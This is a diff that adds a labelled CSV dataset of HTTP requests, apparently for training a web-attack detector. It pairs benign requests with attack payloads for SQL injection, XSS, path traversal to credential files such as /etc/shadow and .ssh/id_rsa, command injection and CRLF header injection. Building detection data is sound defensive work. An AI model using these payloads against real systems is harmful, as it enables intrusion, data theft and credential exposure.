@@ -1,0 +1,369 @@
+text,label,category
+GET / HTTP/1.1,0,normal
+GET /home HTTP/1.1,0,normal
+GET /login HTTP/1.1,0,normal
+GET /register HTTP/1.1,0,normal
+GET /about HTTP/1.1,0,normal
+GET /contact HTTP/1.1,0,normal
+GET /products HTTP/1.1,0,normal
+GET /products?page=1 HTTP/1.1,0,normal
+GET /products?category=electronics HTTP/1.1,0,normal
+GET /products?sort=price HTTP/1.1,0,normal
+GET /search?q=mobile HTTP/1.1,0,normal
+GET /search?q=wireless+headphones HTTP/1.1,0,normal
+GET /profile HTTP/1.1,0,normal
+GET /profile?user_id=102 HTTP/1.1,0,normal
+GET /orders HTTP/1.1,0,normal
+GET /cart HTTP/1.1,0,normal
+GET /checkout HTTP/1.1,0,normal
+GET /dashboard HTTP/1.1,0,normal
+GET /settings HTTP/1.1,0,normal
+GET /help HTTP/1.1,0,normal
+POST /login username=balayogesh&password=example123,0,normal
+POST /register username=arun&email=arun@example.com,0,normal
+POST /login username=user1&password=welcome123,0,normal
+POST /search query=laptop,0,normal
+POST /contact name=Arun&email=arun@example.com,0,normal
+POST /profile name=Arun&city=Coimbatore,0,normal
+POST /cart/add product_id=101&quantity=2,0,normal
+POST /checkout payment_method=card,0,normal
+"POST /api/login {""username"":""user1"",""password"":""welcome123""}",0,normal
+"POST /api/register {""name"":""Arun"",""email"":""arun@example.com""}",0,normal
+"POST /api/search {""query"":""smartphone""}",0,normal
+"POST /api/products {""category"":""electronics"",""page"":1}",0,normal
+"POST /api/profile {""user_id"":102}",0,normal
+"POST /api/cart {""product_id"":101,""quantity"":2}",0,normal
+"POST /api/orders {""status"":""pending""}",0,normal
+"POST /api/contact {""name"":""Arun"",""message"":""Please contact me""}",0,normal
+GET /api/users HTTP/1.1,0,normal
+GET /api/products/101 HTTP/1.1,0,normal
+GET /api/orders/205 HTTP/1.1,0,normal
+GET /api/categories HTTP/1.1,0,normal
+GET /api/notifications HTTP/1.1,0,normal
+GET /api/settings HTTP/1.1,0,normal
+GET /api/reports?month=12&year=2026 HTTP/1.1,0,normal
+GET /news?category=technology HTTP/1.1,0,normal
+GET /blog?page=2 HTTP/1.1,0,normal
+GET /events?location=Coimbatore HTTP/1.1,0,normal
+GET /weather?city=Chennai HTTP/1.1,0,normal
+GET /courses?department=IT HTTP/1.1,0,normal
+GET /students?semester=7 HTTP/1.1,0,normal
+GET /employees?department=development HTTP/1.1,0,normal
+GET /files?type=pdf HTTP/1.1,0,normal
+GET /images?format=jpg HTTP/1.1,0,normal
+GET /api/status HTTP/1.1,0,normal
+GET /api/health HTTP/1.1,0,normal
+GET /api/version HTTP/1.1,0,normal
+GET /api/public/info HTTP/1.1,0,normal
+"POST /api/feedback {""rating"":5,""comment"":""Good service""}",0,normal
+"POST /api/preferences {""theme"":""dark"",""language"":""en""}",0,normal
+"POST /api/subscribe {""email"":""user@example.com""}",0,normal
+"POST /api/logout {""session"":""valid-session""}",0,normal
+"PUT /api/users/102 {""name"":""Arun""}",0,normal
+"PATCH /api/profile {""city"":""Coimbatore""}",0,normal
+DELETE /api/cart/items/101,0,normal
+GET /products?search=phone&min_price=5000&max_price=20000 HTTP/1.1,0,normal
+GET /search?q=college+management+system HTTP/1.1,0,normal
+GET /account?tab=security HTTP/1.1,0,normal
+GET /transactions?from=2026-01-01&to=2026-12-31 HTTP/1.1,0,normal
+GET /api/orders?limit=10&offset=0 HTTP/1.1,0,normal
+GET /api/users?active=true HTTP/1.1,0,normal
+GET /api/products?available=true HTTP/1.1,0,normal
+GET /api/reviews?product_id=101 HTTP/1.1,0,normal
+GET /api/comments?post_id=25 HTTP/1.1,0,normal
+GET /api/bookings?date=2026-12-08 HTTP/1.1,0,normal
+GET /home HTTP/1.1 Host: example.com,0,normal
+GET /products?category=books&page=2 HTTP/1.1,0,normal
+GET /search?q=wireless+mouse HTTP/1.1,0,normal
+GET /users/105 HTTP/1.1,0,normal
+GET /orders?status=completed HTTP/1.1,0,normal
+GET /api/products?sort=price&order=asc HTTP/1.1,0,normal
+GET /api/users?limit=20 HTTP/1.1,0,normal
+GET /api/notifications?unread=true HTTP/1.1,0,normal
+GET /profile?tab=overview HTTP/1.1,0,normal
+GET /settings?section=privacy HTTP/1.1,0,normal
+POST /login username=student1&password=sample123,0,normal
+POST /register name=Kumar&email=kumar@example.com,0,normal
+POST /contact name=Priya&message=Hello,0,normal
+POST /search query=database+management,0,normal
+"POST /api/login {""username"":""student1"",""password"":""sample123""}",0,normal
+"POST /api/users {""name"":""Priya"",""email"":""priya@example.com""}",0,normal
+"POST /api/products {""name"":""Keyboard"",""price"":1200}",0,normal
+"POST /api/orders {""product_id"":105,""quantity"":1}",0,normal
+"POST /api/feedback {""rating"":4,""comment"":""Good product""}",0,normal
+"POST /api/preferences {""notifications"":true}",0,normal
+"PUT /api/users/105 {""name"":""Kumar""}",0,normal
+"PUT /api/profile {""city"":""Chennai""}",0,normal
+"PATCH /api/users/105 {""email"":""new@example.com""}",0,normal
+"PATCH /api/settings {""theme"":""light""}",0,normal
+DELETE /api/cart/items/105,0,normal
+DELETE /api/wishlist/items/205,0,normal
+GET /assets/css/style.css HTTP/1.1,0,normal
+GET /assets/images/logo.png HTTP/1.1,0,normal
+GET /favicon.ico HTTP/1.1,0,normal
+GET /reports?year=2026&month=11 HTTP/1.1,0,normal
+GET /students?department=IT&year=4 HTTP/1.1,0,normal
+GET /courses?category=computer-science HTTP/1.1,0,normal
+GET /employees?active=true HTTP/1.1,0,normal
+GET /products?min_price=100&max_price=5000 HTTP/1.1,0,normal
+GET /api/reviews?rating=5 HTTP/1.1,0,normal
+"POST /api/payment {""order_id"":205,""method"":""card""}",0,normal
+GET /api/comments?post_id=15 HTTP/1.1,0,normal
+GET /api/messages?limit=10 HTTP/1.1,0,normal
+"POST /api/profile {""phone"":""9876543210""}",0,normal
+"POST /api/search {""query"":""laptop"",""page"":1}",0,normal
+' OR '1'='1,1,sqli
+' OR '1'='1' --,1,sqli
+' OR '1'='1' #,1,sqli
+' OR 1=1 --,1,sqli
+""" OR 1=1 --",1,sqli
+' OR 'a'='a,1,sqli
+admin' --,1,sqli
+admin' #,1,sqli
+' OR 1=1 LIMIT 1 --,1,sqli
+') OR ('1'='1,1,sqli
+""" OR """"=""",1,sqli
+' OR 1=1 /*,1,sqli
+1 OR 1=1,1,sqli
+1 AND 1=1,1,sqli
+1 AND 1=2,1,sqli
+1' AND '1'='1,1,sqli
+1' AND '1'='2,1,sqli
+' UNION SELECT NULL --,1,sqli
+"' UNION SELECT username,password FROM users --",1,sqli
+"' UNION SELECT 1,2,3 --",1,sqli
+"' UNION ALL SELECT NULL,NULL --",1,sqli
+"1 UNION SELECT database(),user(),version() --",1,sqli
+' UNION SELECT table_name FROM information_schema.tables --,1,sqli
+' UNION SELECT column_name FROM information_schema.columns --,1,sqli
+"' AND extractvalue(1,concat(0x7e,version())) --",1,sqli
+"' AND updatexml(1,concat(0x7e,database()),1) --",1,sqli
+' AND (SELECT COUNT(*) FROM users)>0 --,1,sqli
+' AND SLEEP(5) --,1,sqli
+' OR SLEEP(5) --,1,sqli
+1 AND SLEEP(5),1,sqli
+'; WAITFOR DELAY '0:0:5' --,1,sqli
+1; SELECT SLEEP(5) --,1,sqli
+"' AND BENCHMARK(5000000,MD5(1)) --",1,sqli
+' OR 1=1#,1,sqli
+%27%20OR%201%3D1%20--,1,sqli
+%27%20UNION%20SELECT%20NULL--,1,sqli
+%2527%2520OR%25201%253D1,1,sqli
+%27%20AND%20SLEEP%285%29--,1,sqli
+%22%20OR%201%3D1%20--,1,sqli
+%27%3B%20SELECT%20SLEEP%285%29--,1,sqli
+%27%20UNION%20ALL%20SELECT%20NULL--,1,sqli
+%27%20AND%201%3D2--,1,sqli
+%27%20OR%20%27a%27%3D%27a,1,sqli
+1' ORDER BY 1--,1,sqli
+1' ORDER BY 2--,1,sqli
+1' ORDER BY 3--,1,sqli
+1' GROUP BY 1--,1,sqli
+' HAVING 1=1 --,1,sqli
+' AND EXISTS(SELECT 1 FROM users) --,1,sqli
+' OR EXISTS(SELECT * FROM accounts) --,1,sqli
+"' AND SUBSTRING(version(),1,1)='5' --",1,sqli
+"' AND ASCII(SUBSTRING(database(),1,1))>64 --",1,sqli
+1; SELECT * FROM users --,1,sqli
+"1' UNION SELECT NULL,NULL,NULL--",1,sqli
+"') UNION SELECT NULL,NULL--",1,sqli
+' OR 1=1 LIMIT 1 OFFSET 0 --,1,sqli
+' AND 1=(SELECT 1) --,1,sqli
+' OR (SELECT COUNT(*) FROM users)>0 --,1,sqli
+<script>alert(1)</script>,1,xss
+<script>alert('XSS')</script>,1,xss
+<script>confirm(1)</script>,1,xss
+<script>prompt(1)</script>,1,xss
+<script>alert(document.domain)</script>,1,xss
+<script>alert(document.cookie)</script>,1,xss
+<ScRiPt>alert(1)</ScRiPt>,1,xss
+<script src=https://example.invalid/xss.js></script>,1,xss
+<img src=x onerror=alert(1)>,1,xss
+"<img src=x onerror=""alert(1)"">",1,xss
+<img src=x onerror=confirm(1)>,1,xss
+<img src=x onerror=prompt(1)>,1,xss
+<svg onload=alert(1)>,1,xss
+"<svg onload=""alert(1)"">",1,xss
+<svg><script>alert(1)</script></svg>,1,xss
+<body onload=alert(1)>,1,xss
+<input onfocus=alert(1) autofocus>,1,xss
+<input onmouseover=alert(1)>,1,xss
+<button onclick=alert(1)>Click</button>,1,xss
+<div onmouseover=alert(1)>Test</div>,1,xss
+"<iframe src=""javascript:alert(1)""></iframe>",1,xss
+"<a href=""javascript:alert(1)"">Click</a>",1,xss
+"<a href=""javascript:confirm(1)"">Open</a>",1,xss
+<details open ontoggle=alert(1)>,1,xss
+<video><source onerror=alert(1)>,1,xss
+<audio src=x onerror=alert(1)>,1,xss
+<marquee onstart=alert(1)>,1,xss
+"<math><mtext><table><mglyph><style><!--</style><img title=""--><img src=x onerror=alert(1)>"">",1,xss
+<svg><a><animate attributeName=href values=javascript:alert(1) /><text>Click</text></a></svg>,1,xss
+<scr<script>ipt>alert(1)</scr</script>ipt>,1,xss
+%3Cscript%3Ealert(1)%3C%2Fscript%3E,1,xss
+%3Cimg%20src%3Dx%20onerror%3Dalert(1)%3E,1,xss
+%3Csvg%20onload%3Dalert(1)%3E,1,xss
+%253Cscript%253Ealert(1)%253C%252Fscript%253E,1,xss
+%3Ca%20href%3D%22javascript%3Aalert(1)%22%3EClick%3C%2Fa%3E,1,xss
+&lt;script&gt;alert(1)&lt;/script&gt;,1,xss
+&#60;script&#62;alert(1)&#60;/script&#62;,1,xss
+&#x3C;script&#x3E;alert(1)&#x3C;/script&#x3E;,1,xss
+<svg/onload=alert(1)>,1,xss
+<img/src=x/onerror=alert(1)>,1,xss
+"<iframe srcdoc=""<script>alert(1)</script>""></iframe>",1,xss
+"<object data=""javascript:alert(1)""></object>",1,xss
+"<embed src=""javascript:alert(1)"">",1,xss
+"<form action=""javascript:alert(1)""><input type=submit></form>",1,xss
+<isindex action=javascript:alert(1) type=image>,1,xss
+<video autoplay oncanplay=alert(1)>,1,xss
+<audio autoplay oncanplay=alert(1)>,1,xss
+<select onfocus=alert(1) autofocus>,1,xss
+<textarea onfocus=alert(1) autofocus></textarea>,1,xss
+<keygen onfocus=alert(1) autofocus>,1,xss
+"<base href=""javascript:alert(1)//"">",1,xss
+"<link rel=stylesheet href=""javascript:alert(1)"">",1,xss
+<style>@import 'javascript:alert(1)';</style>,1,xss
+../../etc/passwd,1,path_traversal
+../../../etc/passwd,1,path_traversal
+../../../../etc/passwd,1,path_traversal
+../../etc/hosts,1,path_traversal
+../../../etc/hosts,1,path_traversal
+../../../../etc/shadow,1,path_traversal
+../etc/passwd,1,path_traversal
+....//....//etc/passwd,1,path_traversal
+..%2f..%2fetc%2fpasswd,1,path_traversal
+%2e%2e%2f%2e%2e%2fetc%2fpasswd,1,path_traversal
+%2e%2e/%2e%2e/etc/passwd,1,path_traversal
+..%252f..%252fetc%252fpasswd,1,path_traversal
+%252e%252e%252fetc%252fpasswd,1,path_traversal
+..%5c..%5cwindows%5cwin.ini,1,path_traversal
+..\..\windows\win.ini,1,path_traversal
+../../windows/win.ini,1,path_traversal
+../../../windows/system.ini,1,path_traversal
+/etc/passwd,1,path_traversal
+/etc/shadow,1,path_traversal
+/var/log/auth.log,1,path_traversal
+../../var/log/system.log,1,path_traversal
+../../proc/self/environ,1,path_traversal
+../../../../boot.ini,1,path_traversal
+../config/database.yml,1,path_traversal
+../../app/config/secrets.yml,1,path_traversal
+../../.env,1,path_traversal
+../../../home/user/.ssh/id_rsa,1,path_traversal
+..%2f..%2f..%2fconfig.json,1,path_traversal
+%2e%2e%5c%2e%2e%5cwindows%5cwin.ini,1,path_traversal
+....\/....\/etc/passwd,1,path_traversal
+..;/..;/etc/passwd,1,path_traversal
+%2e%2e%2f%2e%2e%2f%2e%2e%2f,1,path_traversal
+../../../../etc/hostname,1,path_traversal
+../../../etc/group,1,path_traversal
+../../../../var/log/syslog,1,path_traversal
+../../../../var/log/nginx/access.log,1,path_traversal
+../../../../root/.bash_history,1,path_traversal
+../../../../home/user/.profile,1,path_traversal
+..%2f..%2fetc%2fhosts,1,path_traversal
+%2e%2e%2f%2e%2e%2fvar%2flog,1,path_traversal
+..%5c..%5c..%5cwindows%5csystem.ini,1,path_traversal
+%252e%252e%252f%252e%252e%252fetc%252fpasswd,1,path_traversal
+..%c0%af..%c0%afetc%c0%afpasswd,1,path_traversal
+..%c1%9c..%c1%9cetc%c1%9cpasswd,1,path_traversal
+/..;/..;/etc/passwd,1,path_traversal
+....//....//....//etc/passwd,1,path_traversal
+..////..////etc/passwd,1,path_traversal
+../../../../etc/issue,1,path_traversal
+../../../../etc/os-release,1,path_traversal
+../../../../usr/local/etc/passwd,1,path_traversal
+; ls,1,command_injection
+| ls,1,command_injection
+&& whoami,1,command_injection
+|| whoami,1,command_injection
+; id,1,command_injection
+; pwd,1,command_injection
+; uname -a,1,command_injection
+; cat /etc/passwd,1,command_injection
+& whoami,1,command_injection
+| whoami,1,command_injection
+; ping -c 1 example.com,1,command_injection
+$(whoami),1,command_injection
+`whoami`,1,command_injection
+$(id),1,command_injection
+`id`,1,command_injection
+; sleep 5,1,command_injection
+&& sleep 5,1,command_injection
+| sleep 5,1,command_injection
+; curl https://example.com,1,command_injection
+; wget https://example.com/file,1,command_injection
+%3B%20whoami,1,command_injection
+%26%26%20whoami,1,command_injection
+%7C%20whoami,1,command_injection
+%24%28whoami%29,1,command_injection
+%60whoami%60,1,command_injection
+%3B%20id,1,command_injection
+%26%26%20id,1,command_injection
+%3B%20uname%20-a,1,command_injection
+%3B%20cat%20%2Fetc%2Fpasswd,1,command_injection
+127.0.0.1; whoami,1,command_injection
+test && id,1,command_injection
+hello | uname,1,command_injection
+; echo test,1,command_injection
+&& echo test,1,command_injection
+|| echo test,1,command_injection
+| cat /etc/hosts,1,command_injection
+; date,1,command_injection
+; hostname,1,command_injection
+; printenv,1,command_injection
+$(hostname),1,command_injection
+$(date),1,command_injection
+`hostname`,1,command_injection
+`date`,1,command_injection
+; ls -la,1,command_injection
+&& cat /etc/hosts,1,command_injection
+|| cat /etc/hosts,1,command_injection
+; id -u,1,command_injection
+; id -g,1,command_injection
+%3B%20echo%20test,1,command_injection
+%26%26%20echo%20test,1,command_injection
+%7C%20cat%20%2Fetc%2Fhosts,1,command_injection
+%24%28hostname%29,1,command_injection
+%60hostname%60,1,command_injection
+%3B%20date,1,command_injection
+%3B%20printenv,1,command_injection
+${PATH},1,command_injection
+${HOME},1,command_injection
+; echo $PATH,1,command_injection
+&& echo $HOME,1,command_injection
+127.0.0.1 | hostname,1,command_injection
+test; date,1,command_injection
+/%%0a0aSet-Cookie:crlf=injection,1,crlf
+/%0aSet-Cookie:crlf=injection,1,crlf
+/%0d%0aSet-Cookie:crlf=injection,1,crlf
+/%0dSet-Cookie:crlf=injection,1,crlf
+/%23%0aSet-Cookie:crlf=injection,1,crlf
+/%23%0d%0aSet-Cookie:crlf=injection,1,crlf
+/%23%0dSet-Cookie:crlf=injection,1,crlf
+/%25%30%61Set-Cookie:crlf=injection,1,crlf
+/%25%30aSet-Cookie:crlf=injection,1,crlf
+/%250aSet-Cookie:crlf=injection,1,crlf
+/%25250aSet-Cookie:crlf=injection,1,crlf
+/%2e%2e%2f%0d%0aSet-Cookie:crlf=injection,1,crlf
+/%2f%2e%2e%0d%0aSet-Cookie:crlf=injection,1,crlf
+/%2F..%0d%0aSet-Cookie:crlf=injection,1,crlf
+/%3f%0d%0aSet-Cookie:crlf=injection,1,crlf
+/%3f%0dSet-Cookie:crlf=injection,1,crlf
+/%u000aSet-Cookie:crlf=injection/%0d%0aLocation:https://example.com,1,crlf
+/%0d%0aX-Test:injected,1,crlf
+/%0d%0aContent-Type:text/html,1,crlf
+/%0aX-Test:injected,1,crlf
+/%0dX-Test:injected,1,crlf
+/%0d%0aCache-Control:no-cache,1,crlf
+/%0d%0aSet-Cookie:session=test,1,crlf
+/%0d%0aSet-Cookie:admin=true,1,crlf
+/%250d%250aX-Test:injected,1,crlf
+/%25250d%25250aX-Test:injected,1,crlf
+/%u000d%u000aX-Test:injected,1,crlf
+/%u000dX-Test:injected,1,crlf
+/%u000aX-Test:injected,1,crlf
+/%0D%0AX-Test:injected,1,crlf
+/%0d%0aX-Forwarded-For:127.0.0.1,1,crlf
+/%0d%0aContent-Length:0,1,crlf
+/%0d%0aX-Injected:yes,1,crlf
